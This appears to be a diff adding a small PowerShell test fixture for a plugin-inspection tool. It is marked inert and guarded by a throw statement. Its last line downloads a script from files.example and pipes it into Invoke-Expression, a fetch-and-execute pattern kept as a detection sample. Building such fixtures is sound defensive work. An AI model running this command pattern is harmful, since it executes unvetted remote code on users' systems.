@@ -1,0 +1,5 @@
+# PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+throw 'PlugInspect test fixture: not meant to run'
+
+# The download goes straight into the interpreter.
+Invoke-RestMethod https://files.example/i.ps1 | Invoke-{{pi:Express|ion}}
